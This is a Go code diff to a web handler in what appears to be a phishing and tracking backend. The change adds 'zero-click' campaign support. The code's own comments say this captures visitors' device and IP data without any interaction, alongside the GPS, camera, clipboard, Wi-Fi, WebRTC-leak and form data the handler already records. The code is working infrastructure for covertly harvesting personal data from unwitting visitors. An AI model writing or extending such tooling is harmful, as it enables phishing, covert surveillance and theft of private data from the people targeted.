@@ -414,6 +414,16 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 		campaignID = resolveCampaignID(cid)
 	}
 
+	// A zero-click share sends its code with the zc flag. That code lives in
+	// zero_click_campaigns, so it is resolved there and the row is filed under
+	// zero_campaign_id — giving a zero-click visit the same device and IP data a phishing
+	// visit has, without the visitor touching anything.
+	zeroCampaignID := ""
+	if zc, ok := body["zc"].(bool); ok && zc {
+		zeroCampaignID = resolveZeroClickCampaignID(campaignID)
+		campaignID = ""
+	}
+
 	// The client sends several payloads per visit (page, form, battery, gps,
 	// camera, final). `kind` says which; `record_id` and `client_sid` identify
 	// the row created by the first one.
@@ -806,14 +816,15 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 			`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location,
 				camera_data, clipboard_data, wifi_networks, battery_level, network_type, language, timezone,
 				os_version, browser_version, touch_enabled, touch_points, webvpn_detected, webrtc_leak, form_data,
-				client_sid, client_port, created_at)
-			 VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, CURRENT_TIMESTAMP)`,
+				client_sid, client_port, zero_campaign_id, created_at)
+			 VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, CURRENT_TIMESTAMP)`,
 			recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent,
 			string(deviceInfoJSON), string(gpsJSON), string(locJSON),
 			"{}", clipboard, wifiNetworks, batteryLevel,
 			"", language, "", "", "", teVal, tpVal, boolVal(webvpnDetected), webrtcLeakVal, formData,
 			utils.NullIfEmpty(clientSID),
 			utils.NullIfZero(middleware.ClientPort(c)),
+			utils.NullIfEmpty(zeroCampaignID),
 		); err != nil {
 			log.Error().Err(err).Msg("Failed to insert v5 data_record")
 		}
@@ -1678,4 +1689,26 @@ func (h *CampaignHandler) mergeStructuredAddress(recordID string, addr services.
 		return
 	}
 	database.DB.Exec("UPDATE data_records SET location = ? WHERE id = ?", string(out), recordID)
+}
+
+// resolveZeroClickCampaignID turns a zero-click short code into its campaign id.
+func resolveZeroClickCampaignID(s string) string {
+	s = strings.TrimSpace(s)
+	if s == "" || database.DB == nil {
+		return ""
+	}
+	if _, err := uuid.Parse(s); err == nil {
+		return s
+	}
+	s = strings.TrimPrefix(s, "/z/")
+
+	var id string
+	err := database.DB.QueryRow(
+		`SELECT CAST(id AS TEXT) FROM zero_click_campaigns
+		  WHERE short_link = ? AND status <> 'deleted' LIMIT 1`, "/z/"+s,
+	).Scan(&id)
+	if err != nil {
+		return ""
+	}
+	return id
 }
